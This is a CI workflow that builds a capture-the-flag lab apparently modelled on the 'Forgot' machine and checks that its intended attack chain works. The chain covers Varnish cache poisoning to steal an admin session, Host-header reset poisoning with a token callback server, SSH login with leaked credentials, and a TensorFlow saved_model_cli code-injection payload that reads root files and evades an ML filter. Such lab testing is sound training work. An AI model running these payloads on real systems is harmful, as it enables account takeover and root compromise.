@@ -1,0 +1,296 @@
+name: Forgot full target acceptance
+
+on:
+  push:
+    branches: [lab/htb-forgot]
+    paths:
+      - ".github/workflows/forgot-build.yml"
+      - ".github/workflows/forgot-checks.yml"
+      - "labs/forgot/**"
+      - "challenges/forgot-web/**"
+      - "challenges/forgot-root/**"
+      - "catalog/machine-research.json"
+      - "catalog/web-curriculum.json"
+      - "catalog/web-competencies.json"
+      - "docs/research/HTB_FORGOT_RESEARCH.md"
+      - "docs/WEB_MACHINE_CANDIDATE_CATALOG.md"
+      - "docs/LAB_SKILL_COVERAGE.md"
+      - "docs/EXISTING_WEB_LAB_INVENTORY.md"
+      - "scripts/sync_challenge_writeups.py"
+      - "scripts/generate_lab_skill_coverage.py"
+  pull_request:
+    branches: [main]
+    paths:
+      - ".github/workflows/forgot-build.yml"
+      - ".github/workflows/forgot-checks.yml"
+      - "labs/forgot/**"
+      - "challenges/forgot-web/**"
+      - "challenges/forgot-root/**"
+      - "catalog/machine-research.json"
+      - "catalog/web-curriculum.json"
+      - "catalog/web-competencies.json"
+      - "docs/research/HTB_FORGOT_RESEARCH.md"
+      - "docs/WEB_MACHINE_CANDIDATE_CATALOG.md"
+      - "docs/LAB_SKILL_COVERAGE.md"
+      - "docs/EXISTING_WEB_LAB_INVENTORY.md"
+      - "scripts/sync_challenge_writeups.py"
+      - "scripts/generate_lab_skill_coverage.py"
+  workflow_dispatch:
+
+concurrency:
+  group: ${{ github.event.pull_request.number || github.ref }}
+  cancel-in-progress: true
+
+permissions:
+  contents: read
+
+jobs:
+  target-build:
+    runs-on: ubuntu-latest
+    timeout-minutes: 45
+    steps:
+      - uses: actions/checkout@v4
+      - name: Verify Flag, Challenge and generated Writeup consistency
+        run: |
+          set -euo pipefail
+          python labs/forgot/tests/manifest_check.py
+          python scripts/sync_challenge_writeups.py --lab forgot --check
+      - uses: docker/setup-buildx-action@v3
+      - name: Build single-container target
+        run: docker buildx build --load --pull -f labs/forgot/Dockerfile -t ttp-forgot:ci labs/forgot
+      - name: Start target
+        run: |
+          docker run -d --name forgot-ci --add-host=forgot.trytopwn.test:127.0.0.1 -p 127.0.0.1:18080:80 -p 127.0.0.1:12222:22 ttp-forgot:ci
+      - name: Wait for health
+        run: |
+          for attempt in $(seq 1 180); do
+            state="$(docker inspect --format '{{.State.Health.Status}}' forgot-ci 2>/dev/null || true)"
+            if [ "$state" = "healthy" ]; then exit 0; fi
+            if [ "$state" = "unhealthy" ]; then docker logs forgot-ci; exit 1; fi
+            sleep 2
+          done
+          docker logs forgot-ci
+          exit 1
+      - name: Verify normal application routes and data
+        run: |
+          set -euo pipefail
+          for path in / /about /help /status /login /forgot; do
+            code="$(curl -sS -o /tmp/forgot-page -w '%{http_code}' "http://127.0.0.1:18080$path")"
+            test "$code" = "200"
+            test -s /tmp/forgot-page
+          done
+          docker exec forgot-ci mysql --protocol=socket -N -e "SELECT COUNT(*) FROM app.users" | grep -qx "2"
+          docker exec forgot-ci mysql --protocol=socket -N -e "SELECT COUNT(*) FROM app.tickets" | grep -qx "4"
+          docker exec forgot-ci mysql --protocol=socket -N -e "SELECT COUNT(*) FROM app.admin_tickets" | grep -qx "1"
+          docker exec forgot-ci mysql --protocol=socket -N -e "SHOW COLUMNS FROM app.escalate LIKE 'user'" | grep -q '^user'
+          docker exec forgot-ci test -x /opt/security/ml_security.py
+          docker exec forgot-ci test -r /home/diego/user.txt
+          docker exec forgot-ci test -r /root/root.txt
+          docker exec forgot-ci stat -c '%U:%G:%a' /root/root.txt | grep -qx 'root:root:600'
+          docker exec forgot-ci varnishd -V 2>&1 | grep -q 'varnish-6.2.0'
+          docker exec forgot-ci mysql --version | grep -q '8.0.31'
+          docker exec forgot-ci python3.8 --version | grep -q '3.8.10'
+          docker exec forgot-ci /opt/forgot/venv/bin/python -c 'import tensorflow as tf; assert tf.__version__ == "2.6.3", tf.__version__'
+          test "$(docker exec forgot-ci printenv PYTHONHASHSEED)" = "42"
+          docker exec forgot-ci visudo -cf /etc/sudoers.d/forgot-diego
+          docker exec --user diego forgot-ci sh -c 'test "$(id -u)" != "0" && test ! -r /root/root.txt'
+          docker exec --user diego forgot-ci sudo -n -l | grep -Fq "/opt/security/ml_security.py"
+          docker exec --user diego forgot-ci sudo -n -l | grep -c "NOPASSWD:" | grep -qx "1"
+      - name: Verify authenticated ticket and escalation workflows
+        run: |
+          set -euo pipefail
+          jar=/tmp/forgot-cookies.txt
+          curl -fsS -c "$jar" -b "$jar" -H 'Host: forgot.trytopwn.test' \
+            -d 'username=robert-dev-10090&password=not-known-to-player' \
+            -L http://127.0.0.1:18080/login -o /tmp/forgot-login.html
+          grep -q 'Logged In As robert-dev-10090' /tmp/forgot-login.html
+          curl -fsS -b "$jar" -H 'Host: forgot.trytopwn.test' \
+            http://127.0.0.1:18080/tickets -o /tmp/forgot-tickets.html
+          grep -q 'My support tickets' /tmp/forgot-tickets.html
+          curl -fsS -b "$jar" -H 'Host: forgot.trytopwn.test' \
+            http://127.0.0.1:18080/escalate -o /tmp/forgot-escalate.html
+          grep -q 'Request an administrator review' /tmp/forgot-escalate.html
+          curl -fsS -b "$jar" -H 'Host: forgot.trytopwn.test' \
+            -d 'issue=Support+portal+question&link=http%3A%2F%2Fforgot.trytopwn.test%2Fhelp&reason=Please+review+this+ordinary+support+request.' \
+            -L http://127.0.0.1:18080/escalate -o /tmp/forgot-escalate-submit.html
+          grep -q 'queued for administrator review' /tmp/forgot-escalate-submit.html
+          docker exec forgot-ci mysql --protocol=socket -N -e "SELECT COUNT(*) FROM app.escalate WHERE issue='Support portal question' AND link='http://forgot.trytopwn.test/help'" | grep -qx "1"
+      - name: Verify clean-cache control before administrator visit
+        run: |
+          set -euo pipefail
+          code="$(curl -sS -D /tmp/forgot-clean-cache-headers -o /tmp/forgot-clean-cache-body -w '%{http_code}' -H 'Host: forgot.trytopwn.test' http://127.0.0.1:18080/admin_tickets/static/ci-clean-cache-control)"
+          echo "clean-cache-status=$code"
+          grep -E '^(HTTP/|Location:|Via:|X-Varnish:)' /tmp/forgot-clean-cache-headers || true
+          test "$code" = "302"
+          ! grep -q 'Logged In As admin' /tmp/forgot-clean-cache-body
+          ! grep -q 'Infrastructure access review' /tmp/forgot-clean-cache-body
+      - name: Verify administrator wildcard route and Varnish cache leak
+        run: |
+          set -euo pipefail
+          cache_url='http://forgot.trytopwn.test/admin_tickets/static/ci-cache-proof'
+          curl -fsS -b /tmp/forgot-cookies.txt -H 'Host: forgot.trytopwn.test' \
+            --data-urlencode 'issue=Support portal question' \
+            --data-urlencode "link=${cache_url}" \
+            --data-urlencode 'reason=Please review this support request.' \
+            -L http://127.0.0.1:18080/escalate -o /tmp/forgot-cache-submit.html
+          grep -q 'queued for administrator review' /tmp/forgot-cache-submit.html
+          for attempt in $(seq 1 45); do
+            visited="$(docker exec forgot-ci mysql --protocol=socket -N -e "SELECT visited FROM app.escalate WHERE link='http://forgot.trytopwn.test/admin_tickets/static/ci-cache-proof' ORDER BY id DESC LIMIT 1")"
+            if [ "$visited" = "1" ]; then break; fi
+            sleep 1
+          done
+          test "$visited" = "1"
+          curl -fsS -D /tmp/forgot-cache-headers -o /tmp/forgot-cache-body \
+            -H 'Host: forgot.trytopwn.test' http://127.0.0.1:18080/admin_tickets/static/ci-cache-proof
+          grep -q 'Logged In As admin' /tmp/forgot-cache-body
+          grep -q 'Infrastructure access review' /tmp/forgot-cache-body
+          grep -qi '^Via:.*varnish' /tmp/forgot-cache-headers
+          grep -qi '^X-Varnish:' /tmp/forgot-cache-headers
+          admin_cookie="$(grep -i '^Set-Cookie: session=' /tmp/forgot-cache-headers | head -n 1 | cut -d= -f2- | cut -d';' -f1 | tr -d '\r')"
+          test -n "$admin_cookie"
+          curl -fsS -H 'Host: forgot.trytopwn.test' -H "Cookie: session=$admin_cookie" \
+            http://127.0.0.1:18080/admin_tickets -o /tmp/forgot-admin-tickets.html
+          grep -q 'Infrastructure access review' /tmp/forgot-admin-tickets.html
+      - name: Verify recovered SSH credential, User Flag and privileged review
+        run: |
+          set -euo pipefail
+          diego_password="$(python3 -c 'import re; s=open("/tmp/forgot-cache-body").read(); m=re.search(r"diego / ([^< ]+)", s); print(m.group(1).rstrip(".") if m else "")')"
+          test -n "$diego_password"
+          sudo apt-get update -qq
+          sudo apt-get install -y -qq sshpass
+          sshpass -p "$diego_password" ssh -p 12222 \
+            -o StrictHostKeyChecking=no \
+            -o UserKnownHostsFile=/dev/null \
+            diego@127.0.0.1 'cat /home/diego/user.txt' > /tmp/forgot-user-flag
+          python3 -c 's=open("/tmp/forgot-user-flag").read().strip(); assert s.startswith("TTP{") and s.endswith("}")'
+          docker exec forgot-ci sh -c "printf '%s' 'TTP_FORGOT_ROOT_READ_OK' > /tmp/forgot-root-canary && chown root:root /tmp/forgot-root-canary && chmod 0400 /tmp/forgot-root-canary"
+          docker exec --user diego forgot-ci sh -c 'test ! -r /tmp/forgot-root-canary'
+          root_probe="$(cat <<'PAYLOAD'
+          hello=print('TTP_ROOT_CONTEXT '+open('/proc/self/status').read().split('Uid:')[1].splitlines()[0]+' TTP_ROOT_READ_CANARY '+open('/tmp/forgot-root-canary').read().strip()+' TTP_ROOT_FLAG_SHA256 '+__import__('hashlib').sha256(open('/root/root.txt','rb').read()).hexdigest())#<script src='http://example.test/xss.js'></script>
+          PAYLOAD
+          )"
+          flag_probe="$(cat labs/forgot/tests/root_probe.txt)"
+          curl -fsS -b /tmp/forgot-cookies.txt -c /tmp/forgot-cookies.txt \
+            -H 'Host: forgot.trytopwn.test' \
+            --data-urlencode 'issue=Support portal question' \
+            --data-urlencode 'link=http://forgot.trytopwn.test/help' \
+            --data-urlencode "reason=$root_probe" \
+            -L http://127.0.0.1:18080/escalate -o /tmp/forgot-root-review-submit.html
+          grep -qi 'queued for administrator review' /tmp/forgot-root-review-submit.html
+          curl -fsS -b /tmp/forgot-cookies.txt -c /tmp/forgot-cookies.txt \
+            -H 'Host: forgot.trytopwn.test' \
+            --data-urlencode 'issue=Support portal question' \
+            --data-urlencode 'link=http://forgot.trytopwn.test/help' \
+            --data-urlencode "reason=$flag_probe" \
+            -L http://127.0.0.1:18080/escalate -o /tmp/forgot-root-flag-review-submit.html
+          grep -qi 'queued for administrator review' /tmp/forgot-root-flag-review-submit.html
+          sshpass -p "$diego_password" ssh -p 12222 \
+            -o StrictHostKeyChecking=no \
+            -o UserKnownHostsFile=/dev/null \
+            diego@127.0.0.1 'sudo -n /opt/security/ml_security.py' > /tmp/forgot-root-review.log
+          grep -Eq 'TTP_ROOT_CONTEXT[[:space:]]+0[[:space:]]+0[[:space:]]+0[[:space:]]+0' /tmp/forgot-root-review.log
+          grep -Fq 'TTP_ROOT_READ_CANARY TTP_FORGOT_ROOT_READ_OK' /tmp/forgot-root-review.log
+          expected_root_sha="$(sha256sum labs/forgot/flags/root.txt | awk '{print $1}')"
+          grep -Fq "TTP_ROOT_FLAG_SHA256 $expected_root_sha" /tmp/forgot-root-review.log
+          expected_root_flag="$(tr -d '\r\n' < labs/forgot/flags/root.txt)"
+          grep -Fq "TTP_ROOT_FLAG_VALUE $expected_root_flag" /tmp/forgot-root-review.log
+      - name: Verify Host-header reset visitor and external attacker callback
+        run: |
+          set -euo pipefail
+          host_gateway="$(docker network inspect bridge --format '{{(index .IPAM.Config 0).Gateway}}')"
+          test -n "$host_gateway"
+          nohup python3 -m http.server 18081 --bind 0.0.0.0 --directory /tmp >/tmp/forgot-reset-callback.log 2>&1 &
+          callback_pid=$!
+          trap 'kill "$callback_pid" 2>/dev/null || true' EXIT
+          curl -fsS -H "Host: ${host_gateway}:18081" \
+            'http://127.0.0.1:18080/forgot?username=robert-dev-10090' >/tmp/forgot-reset-response
+          grep -q 'Password reset link has been sent' /tmp/forgot-reset-response
+          for attempt in $(seq 1 45); do
+            if grep -q 'GET /reset?token=' /tmp/forgot-reset-callback.log; then break; fi
+            sleep 1
+          done
+          grep -q 'GET /reset?token=' /tmp/forgot-reset-callback.log
+          reset_path="$(sed -n 's/.*"GET \(\/reset?token=[^ ]*\) HTTP\/.*/\1/p' /tmp/forgot-reset-callback.log | tail -n 1)"
+          test -n "$reset_path"
+          curl -fsS -H 'Host: forgot.trytopwn.test' -X POST \
+            --data-urlencode 'password=not-known-to-player' \
+            --data-urlencode 'confirm=not-known-to-player' \
+            "http://127.0.0.1:18080${reset_path}" | grep -q 'Password updated'
+      - name: Verify vulnerable TensorFlow parser and ML gate
+        run: |
+          set -euo pipefail
+          flag_probe="$(cat labs/forgot/tests/root_probe.txt)"
+          docker exec -i -e TTP_FLAG_PROBE="$flag_probe" forgot-ci /opt/forgot/venv/bin/python - <<'PY' | tee /tmp/forgot-tensorflow-ml.log
+          from tensorflow.python.tools.saved_model_cli import preprocess_input_exprs_arg_string
+          payload = "hello=40+2#<script src='http://example.test/xss.js'></script>"
+          parsed = preprocess_input_exprs_arg_string(payload, safe=False)
+          assert parsed["hello"] == 42, parsed
+          import os
+          import pickle
+          import numpy as np
+          import sys
+          sys.path.insert(0, "/opt/forgot/scripts")
+          from ml_features import feature_vector
+          names = ["DecisionTreeClassifier.sav","SVC.sav","GaussianNB.sav","KNeighborsClassifier.sav","RandomForestClassifier.sav","MLPClassifier.sav"]
+          X = np.asarray([feature_vector(payload)], dtype=np.float64)
+          X_repeat = np.asarray([feature_vector(payload)], dtype=np.float64)
+          np.testing.assert_array_equal(X, X_repeat)
+          assert X.shape == (1, 26), X.shape
+          models = [pickle.load(open("/opt/security/lib/"+name,"rb")) for name in names]
+          predictions = [int(model.predict(X)[0]) for model in models]
+          score = sum(w*p for w,p in zip((.175,.15,.05,.075,.25,.30),predictions))
+          assert score >= .5, (score,predictions)
+          root_probe = "hello=print('TTP_ROOT_CONTEXT '+open('/proc/self/status').read().split('Uid:')[1].splitlines()[0]+' TTP_ROOT_READ_CANARY '+open('/tmp/forgot-root-canary').read().strip()+' TTP_ROOT_FLAG_SHA256 '+__import__('hashlib').sha256(open('/root/root.txt','rb').read()).hexdigest())#<script src='http://example.test/xss.js'></script>"
+          root_X = np.asarray([feature_vector(root_probe)], dtype=np.float64)
+          root_predictions = [int(model.predict(root_X)[0]) for model in models]
+          root_score = sum(w*p for w,p in zip((.175,.15,.05,.075,.25,.30),root_predictions))
+          assert root_score >= .5, (root_score,root_predictions)
+          flag_probe = os.environ["TTP_FLAG_PROBE"]
+          flag_X = np.asarray([feature_vector(flag_probe)], dtype=np.float64)
+          flag_predictions = [int(model.predict(flag_X)[0]) for model in models]
+          flag_score = sum(w*p for w,p in zip((.175,.15,.05,.075,.25,.30),flag_predictions))
+          assert flag_score >= .5, (flag_score,flag_predictions)
+          benign = "Please review the account report and help center page."
+          benign_X = np.asarray([feature_vector(benign)], dtype=np.float64)
+          benign_predictions = [int(model.predict(benign_X)[0]) for model in models]
+          benign_score = sum(w*p for w,p in zip((.175,.15,.05,.075,.25,.30),benign_predictions))
+          assert benign_score < .5, (benign_score,benign_predictions)
+          print("TTP_TF_PARSER_PASS", parsed["hello"])
+          print("TTP_ML_GATE_PASS", score, "root_probe:", root_score, "flag_probe:", flag_score, "benign:", benign_score)
+          PY
+          grep -q 'TTP_TF_PARSER_PASS 42' /tmp/forgot-tensorflow-ml.log
+          grep -q 'TTP_ML_GATE_PASS' /tmp/forgot-tensorflow-ml.log
+      - name: Verify patched TensorFlow 2.6.4 CLI negative control
+        run: |
+          set -euo pipefail
+          curl -fsSL --retry 5 --retry-delay 3 --retry-connrefused --connect-timeout 30 --max-time 120 \
+            https://raw.githubusercontent.com/tensorflow/tensorflow/v2.6.4/tensorflow/python/tools/saved_model_cli.py \
+            -o /tmp/tensorflow-2.6.4-saved_model_cli.py
+          python labs/forgot/tests/tensorflow_patch_check.py /tmp/tensorflow-2.6.4-saved_model_cli.py
+      - name: Verify service and database persistence after container restart
+        run: |
+          set -euo pipefail
+          before="$(docker exec forgot-ci mysql --protocol=socket -N -e 'SELECT COUNT(*) FROM app.escalate')"
+          test "$before" -gt 0
+          docker restart forgot-ci
+          healthy=0
+          for attempt in $(seq 1 90); do
+            state="$(docker inspect --format '{{.State.Health.Status}}' forgot-ci 2>/dev/null || true)"
+            if [ "$state" = "healthy" ]; then healthy=1; break; fi
+            if [ "$state" = "unhealthy" ]; then docker logs forgot-ci; exit 1; fi
+            sleep 2
+          done
+          test "$healthy" = "1"
+          after="$(docker exec forgot-ci mysql --protocol=socket -N -e 'SELECT COUNT(*) FROM app.escalate')"
+          test "$before" = "$after"
+          curl -fsS http://127.0.0.1:18080/status | grep -q 'All systems operational'
+          docker exec forgot-ci test -s /home/diego/user.txt
+          docker exec forgot-ci test -s /root/root.txt
+      - name: Record image and runtime metrics
+        run: |
+          docker image inspect ttp-forgot:ci --format 'image_bytes={{.Size}}'
+          docker stats --no-stream --format 'memory={{.MemUsage}} pids={{.PIDs}}' forgot-ci
+          docker logs forgot-ci
+      - name: Cleanup
+        if: always()
+        run: docker rm -f forgot-ci || true
